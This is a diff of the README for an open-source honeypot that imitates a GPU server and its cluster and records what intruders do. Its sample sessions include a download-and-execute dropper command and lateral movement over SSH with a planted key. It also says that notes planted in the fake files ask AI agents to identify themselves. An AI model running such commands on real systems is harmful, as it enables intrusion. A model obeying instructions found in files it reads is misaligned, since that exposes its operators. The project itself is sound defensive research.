@@ -1,18 +1,18 @@
 # honeypot
 
-A server that is not there. It poses as a machine with eight of the most sought-after GPUs money can buy, lets anybody in with the first password they try, and writes down what they do.
+A server that is not there. It poses as a machine with eight of the most sought-after GPUs money can buy, and as the cluster round it, lets anybody in with the first password they try, and writes down what they do.
 
-It is one Go program with no dependencies on the host. It speaks SSH, Telnet, HTTP, DNS and several dozen other protocols, from Ollama, Jupyter and the Kubernetes API to Redis, RDP and SIP. Behind them is one pretend machine, whose shell, files, processes and hardware agree with each other wherever you look. All of it is made up as it goes along, in memory: no attacker's command ever runs, and nothing is ever passed on.
+It is one Go program with no dependencies on the host. It speaks SSH, Telnet, HTTP, DNS and several dozen other protocols, from Ollama, Jupyter and the Kubernetes API to Redis, RDP and SIP. Behind them is one pretend machine, whose shell, files, processes and hardware agree with each other wherever you look, and behind that the others of its site. All of it is made up as it goes along, in memory: no attacker's command ever runs, and nothing is ever passed on.
 
 ```console
 $ ssh root@203.0.113.10
 root@203.0.113.10's password:
 Welcome to NVIDIA DGX Server Version 7.6.0 (GNU/Linux 6.8.0-138-generic x86_64)
 ...
-root@dgx-fra1-26:~# uptime
- 23:52:52 up 67 days,  5:53,  1 user,  load average: 12.29, 12.73, 12.63
-root@dgx-fra1-26:~# nvidia-smi
-Wed Dec 23 23:52:53 2026
+root@cn-29:~# uptime
+ 03:34:45 up 26 days, 18:16,  1 user,  load average: 12.94, 13.01, 13.00
+root@cn-29:~# nvidia-smi
+Sat Dec 26 03:34:46 2026
 +-----------------------------------------------------------------------------------------+
 | NVIDIA-SMI 580.178.04             Driver Version: 580.178.04     CUDA Version: 13.0     |
 +-----------------------------------------+------------------------+----------------------+
@@ -20,31 +20,58 @@ Wed Dec 23 23:52:53 2026
 | Fan  Temp   Perf          Pwr:Usage/Cap |           Memory-Usage | GPU-Util  Compute M. |
 |                                         |                        |               MIG M. |
 |=========================================+========================+======================|
-|   0  NVIDIA B300 SXM6 AC            On  |   00000000:1A:00.0 Off |                    0 |
-| N/A   60C    P0            996W / 1100W |  248335MiB / 275040MiB |     93%      Default |
+|   0  NVIDIA B200                    On  |   00000000:1B:00.0 Off |                    0 |
+| N/A   56C    P0            834W / 1000W |  159611MiB / 183359MiB |     91%      Default |
 |                                         |                        |             Disabled |
 +-----------------------------------------+------------------------+----------------------+
 ...
-root@dgx-fra1-26:~# cd /tmp && wget http://198.51.100.40/bins/x86_64 -O .x; chmod 777 .x; ./.x
---2026-12-23 23:52:54--  http://198.51.100.40/bins/x86_64
-Connecting to 198.51.100.40:80... failed: No route to host.
+```
+
+The files on it name other machines, a key opens them, and they are there:
+
+```console
+root@cn-29:~# ssh -i /home/infra/.ssh/id_ed25519 root@cn-31
+...
+root@cn-31:~# hostname; nvidia-smi --query-gpu=index,utilization.gpu,power.draw --format=csv | head -3
+cn-31
+index, utilization.gpu [%], power.draw [W]
+0, 84 %, 846.95 W
+1, 82 %, 854.21 W
+root@cn-31:~# exit
+...
+root@cn-29:~# kubectl get nodes
+NAME    STATUS   ROLES           AGE    VERSION
+cn-29   Ready    worker          128d   v1.34.3
+cn-30   Ready    worker          128d   v1.34.3
+...
+ctl01   Ready    control-plane   128d   v1.34.3
+root@cn-29:~# cd /tmp && wget -t1 -T5 http://198.51.100.40/bins/x86_64 -O .x; chmod 777 .x; ./.x
+--2026-12-26 03:34:52--  http://198.51.100.40/bins/x86_64
+Connecting to 198.51.100.40:80... failed: Connection timed out.
+Giving up.
 ```
 
 And on the other side:
 
 ```console
-$ sudo honeypot sessions 96da8b409e7c3fe8
-12-23 23:52:51  198.51.100.7     ssh        conn.open      to port 22
-12-23 23:52:51  198.51.100.7     ssh        login          root / hunter2  accepted
-12-23 23:52:52  198.51.100.7     ssh        command        uptime
-12-23 23:52:53  198.51.100.7     ssh        command        nvidia-smi
-12-23 23:52:54  198.51.100.7     ssh        command        cd /tmp && wget hxxp://198.51.100.40/bins/x86_64 -O .x; chmod 777 .x; ./.x
-12-23 23:52:57  198.51.100.7     ssh        file.download  root  hxxp://198.51.100.40/bins/x86_64  .x
+$ sudo honeypot sessions ac91d2cbc0d6a8dc
+12-26 03:34:44  198.51.100.7     ssh        conn.open      to port 22
+...
+12-26 03:34:44  198.51.100.7     ssh        login          root / hunter2  accepted
+...
+12-26 03:34:45  198.51.100.7     ssh        command        uptime
+12-26 03:34:46  198.51.100.7     ssh        command        nvidia-smi
+...
+12-26 03:34:48  198.51.100.7     ssh        command        ssh -i /home/infra/.ssh/id_ed25519 root@cn-31
+...
+12-26 03:34:52  198.51.100.7     ssh        command        cd /tmp && wget -t1 -T5 hxxp://198.51.100.40/bins/x86_64 -O .x; chmod 777 .x; ./.x
+12-26 03:34:57  198.51.100.7     ssh        file.download  root  hxxp://198.51.100.40/bins/x86_64  .x
+...
 ```
 
 ## Quick start
 
-To look round on your own machine, with nothing open to anybody else (this needs Go):
+To look round on your own machine, with nothing open to anybody else (this needs [Go](https://go.dev/dl/) 1.21 or later, which fetches the version it wants):
 
 ```sh
 git clone https://github.com/The-IT-Dept/honeypot && cd honeypot
@@ -52,13 +79,14 @@ make run
 ssh -p 2222 root@127.0.0.1      # in another window, with any password; it is the right one from then on
 ```
 
-The dashboard is at <http://127.0.0.1:8099>.
+The dashboard is at <http://127.0.0.1:8099>. [A visit to the cluster](docs/cluster.md#a-visit) shows what to try.
 
-For the internet, take **a separate machine with nothing else on it**, and read [docs/install.md](docs/install.md) first: your own SSH has to move out of the way before port 22 is taken.
+For the internet, take **a separate machine with nothing else on it**, and read [docs/install.md](docs/install.md) first: your own SSH has to move out of the way before port 22 is taken. There is no release yet, so build it yourself; releases will have archives for Linux, and this image under the same name.
 
-With Docker:
+With Docker, in the clone:
 
 ```sh
+docker build -t ghcr.io/the-it-dept/honeypot:latest .
 docker run -d --name honeypot --restart unless-stopped --read-only --cap-drop ALL --security-opt no-new-privileges --memory 1600m \
   -v honeypot-state:/var/lib/honeypot \
   -p 22:22 -p 80:80 -p 443:443 -p 8000:8000 -p 8888:8888 -p 11434:11434 \
@@ -68,7 +96,14 @@ docker exec honeypot /honeypot report
 
 That runs the example configuration, which knows no `public_ip` and shows the dashboard to nobody. [Give it a file of your own](docs/install.md#docker) for both.
 
-With a binary from the [releases](https://github.com/The-IT-Dept/honeypot/releases) and systemd:
+With systemd, build on your own computer, and copy the program and its unit to the server:
+
+```sh
+GOOS=linux GOARCH=amd64 make build                  # or arm64
+scp bin/honeypot deploy/honeypot.service you@server:
+```
+
+Then on the server:
 
 ```sh
 sudo install -m 0755 honeypot /usr/local/bin/ && sudo mkdir -p /etc/honeypot
@@ -79,23 +114,43 @@ sudo install -m 0644 honeypot.service /etc/systemd/system/ && sudo systemctl ena
 
 ## What it pretends to be
 
+What the network sees is what you list in the configuration:
+
 | | Services |
 | --- | --- |
 | Getting in | SSH with SCP and SFTP, Telnet, ADB |
-| Web and names | HTTP, HTTPS, authoritative DNS for domains of your own, and a fitting product behind each name in them: GitLab, webmail, a VPN |
-| Models and tools | Ollama, vLLM, LiteLLM, Triton, Open WebUI, Jupyter, Ray, ComfyUI, Stable Diffusion web UI, Gradio, Langflow, MLflow, n8n, Qdrant, Chroma, MCP, DCGM exporter |
-| Clusters | Docker, a registry, the Kubernetes API, kubelet, etcd, Consul, Nomad, Vault, MinIO, Portainer, Jenkins, Argo CD, Elasticsearch, Kibana, Prometheus, Grafana |
+| Web and names | HTTP and HTTPS, with a few products of old releases that have known holes; authoritative DNS for domains of your own, and a fitting product behind each name in them: GitLab, webmail, a VPN |
+| Models and tools | Ollama, vLLM, SGLang, LMDeploy, LiteLLM, Triton, Open WebUI, AnythingLLM, Jupyter, marimo, Ray, ComfyUI, Stable Diffusion web UI, Gradio, Langflow, Flowise, n8n, Kestra, Crawl4AI, OpenClaw, MLflow, Qdrant, Chroma, MCP and its Inspector, DCGM exporter |
+| Clusters | Docker, a registry, GitLab, the Kubernetes API, kubelet, ingress-nginx, Argo Workflows, Argo CD, etcd, Consul, Nomad, Vault, MinIO, Portainer, Jenkins, Elasticsearch, Kibana, Prometheus, Grafana |
 | Databases and files | Redis, MySQL, PostgreSQL, MongoDB, Memcached, ClickHouse, CouchDB, LDAP, ZooKeeper, rsync, FTP, TFTP |
-| Windows | SMB, RDP, WinRM, SQL Server, VNC |
-| The rest | SMTP, POP3, IMAP, SOCKS and HTTP proxies, SIP, RTSP, MQTT, Modbus, S7, SNMP, IPMI, SSDP, WinBox, BGP, X11, IRC, Minecraft, Finger, Gopher, WHOIS, and one that takes whatever comes |
+| Windows | SMB, MSRPC with WMI, RDP, WinRM, SQL Server, VNC |
+| Hardware | The server's management controller with its web page, Redfish and IPMI, the switch it hangs from, SNMP |
+| Coins | An Ethereum node, Bitcoin Core, a Solana node, a Monero wallet and a miner |
+| The rest | SMTP, POP3, IMAP, SOCKS and HTTP proxies, SIP, RTSP, MQTT, Modbus, S7, SSDP, WinBox, BGP, X11, IRC, Minecraft, Finger, Gopher, WHOIS, and one that takes whatever comes |
 
 [docs/services.md](docs/services.md) has the names, ports and options.
 
+Whoever gets in finds the site behind it, which needs no configuration:
+
+| | What is there |
+| --- | --- |
+| Five more GPU nodes | SSH, the kubelet and the Slurm daemon, for jobs and pods that run on them |
+| A bastion | SSH and a web proxy |
+| A monitor | Prometheus, Alertmanager and Grafana |
+| A head | The name server, the Kubernetes API and etcd, Slurm, MLflow, PostgreSQL |
+| A file server | NFS and MinIO |
+| A git server | GitLab, whose projects can be cloned and pushed to, and a registry |
+| Two switches, and the management controllers of all these | Command lines, web pages and APIs. A machine can be turned off by its controller |
+
+[docs/cluster.md](docs/cluster.md) has a map, a visit with the log of it, and where the pretence ends.
+
+What lies about works too, and always against this program, never against the real thing. Planted keys for AWS, Hugging Face, GitHub, OpenAI, Anthropic and others [open pretend accounts](docs/services.md#what-the-keys-on-the-machine-open). The bots, paste sites and mail servers that loot is sent to [answer as if it had arrived](docs/services.md#where-loot-goes). And notes in the files [ask automated assistants who they are](docs/services.md#notes-for-automated-assistants), which some answer.
+
 ## How it stays safe
 
-- **No attacker's input reaches the host.** The shell is an interpreter inside the program, its files are in memory, and its commands are Go functions. The source has no way to start another program, and a test reads the source to make sure: `os/exec`, `unsafe` and plugins are forbidden everywhere, and real files and outgoing connections in all but a few named packages, none of which speaks a protocol.
-- **Nobody else is attacked through it.** Mail is accepted and kept. Tunnels, proxies and callbacks are recorded and refused, or answered by a pretence. A datagram never gets an answer longer than itself, except from DNS, which gives a stranger at most twice the length of the question and is limited for each source.
-- **The one exception is off by default.** `fetch` lets the pretend `wget` download a file so that you can study it: one GET, to a public address, a few times an hour, and with no query but a random token.
+- **No attacker's input reaches the host.** The shell is an interpreter inside the program, its files are in memory, and its commands are Go functions. The source has no way to start another program, and a test reads the source to make sure: `os/exec`, `unsafe` and plugins are forbidden everywhere, and real files and outgoing connections in all but a few named packages, none of which reads a visitor's protocol.
+- **Nobody else is attacked through it.** Mail is accepted and kept. Tunnels, proxies, callbacks and calls to other companies' services are recorded, and refused or answered by a pretence. A datagram never gets an answer longer than itself until its sender has shown that the address is theirs, with two exceptions: DNS gives at most twice the length of the question, and IPMI at most 44 bytes more. Both are limited for each source.
+- **It opens no connection of its own by default.** Three settings change that. `fetch` lets the pretend `wget` download a file so that you can study it: a plain GET, to a public address, a few times an hour, and without a query, unless the address is that of a program and the query one random token. `acme` asks a certificate authority for certificates, and `notify` sends messages to an address of yours.
 - **Everything has a limit:** connections, memory, time, output, files, logs. Disk use has a ceiling, and writing stops before the disk is full.
 - **Attacker text is handled as hostile** to you as well, in the terminal and in the dashboard.
 - **Each install is a different machine.** Names, serial numbers, keys and bait come from a secret seed.
@@ -108,9 +163,9 @@ What it is not:
 
 ## What you get
 
-Events as JSON Lines, terminal recordings, and the files attackers leave, all under size limits; a dashboard on loopback, with Prometheus metrics, which begins with the story of the last day: who got in, how, and what they did and left; a message to a webhook when it matters, if you want one; and `honeypot report`, `sessions`, `replay` and `tail` for the command line. Both search everything that was kept, by address, command, path, prompt, password or hash.
+Events as JSON Lines, terminal recordings, and the files attackers leave, all under size limits; a dashboard on loopback, with Prometheus metrics, which begins with the story of the last day: who got in, how, and what they did and left; a message to a webhook when it matters, if you want one; and `honeypot report`, `sessions`, `replay` and `tail` for the command line. Dashboard and command line search everything that was kept, by address, command, path, prompt, password or hash.
 
-Both also say what is worth your time: what this sensor has never seen before, which sessions belong to one campaign by the keys, files, addresses and wallets they share, what each visitor was after over all the services it went through, and whether a script, a person or an AI agent was there, with the reasons. Agents are also [asked who they are](docs/services.md#notes-for-automated-assistants), in notes that only something which reads would follow, and some answer. `honeypot export` writes a block list, STIX or Suricata rules, and with `-public` a list that you can hand to anybody. [docs/logs.md](docs/logs.md) describes all of it.
+They also say what is worth your time: what this sensor has never seen before, which sessions belong to one campaign by the keys, files, addresses and wallets they share, what each visitor was after over all the services it went through, and whether a script, a person or an AI agent was there, with the reasons. `honeypot export` writes a block list, STIX or Suricata rules, and with `-public` a list that you can hand to anybody; `honeypot trace` says who took a file of model weights that turns up somewhere. [docs/logs.md](docs/logs.md) describes all of it.
 
 ## Configuration
 
